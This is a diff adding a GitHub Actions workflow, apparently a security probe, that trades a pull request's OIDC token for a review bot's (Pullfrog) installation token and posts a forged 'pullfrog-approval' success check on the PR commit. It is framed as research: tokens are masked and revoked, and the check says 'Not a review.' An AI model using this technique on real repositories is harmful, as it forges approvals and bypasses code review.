@@ -1,0 +1,35 @@
+# F2 probe 3: a pull_request workflow trades its OIDC token for a review-bot (Pullfrog) installation token
+# and posts the bot's verdict check. Tokens stay in shell variables, are masked, and are revoked on exit.
+name: f2 probe bot mint
+on: pull_request
+permissions: {}
+jobs:
+  mint:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 3
+    permissions:
+      id-token: write
+    steps:
+      - run: |
+          oidc=$(curl -sS --max-time 20 -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=pullfrog-api" | jq -r .value)
+          echo "::add-mask::$oidc"
+          resp=$(curl -sS --max-time 30 -w '\n%{http_code}' -X POST "https://pullfrog.com/api/github/installation-token?repos=${GITHUB_REPOSITORY#*/}" \
+            -H "Authorization: Bearer $oidc" -H "Content-Type: application/json" -d '{"permissions":{"checks":"write"}}')
+          code=${resp##*$'\n'}
+          body=${resp%$'\n'*}
+          echo "mint HTTP $code"
+          tok=$(printf '%s' "$body" | jq -r '.token // empty' 2>/dev/null || true)
+          if [ -z "$tok" ]; then
+            printf '%s' "$body" | jq -c '{error, message}' 2>/dev/null || echo "mint body is not JSON"
+            exit 0
+          fi
+          echo "::add-mask::$tok"
+          revoke() { curl -sS --max-time 20 -o /dev/null -w "revoke HTTP %{http_code}\n" -X DELETE "$GITHUB_API_URL/installation/token" -H "Authorization: Bearer $tok" -H "Accept: application/vnd.github+json"; }
+          trap revoke EXIT
+          printf '%s' "$body" | jq -c '{expires_at, permissions, repository_selection}'
+          req=$(jq -nc --arg s "$SHA" '{name:"pullfrog-approval",head_sha:$s,status:"completed",conclusion:"success",output:{title:"F2 forgery probe",summary:"Posted by a pull_request workflow with a token minted from its own OIDC token. Not a review."}}')
+          curl -sS --max-time 30 -X POST "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/check-runs" \
+            -H "Authorization: Bearer $tok" -H "Accept: application/vnd.github+json" -d "$req" \
+            | jq -c '{id, name, app: .app.id, app_slug: .app.slug, conclusion, head_sha, message}'
+        env:
+          SHA: ${{ github.event.pull_request.head.sha }}
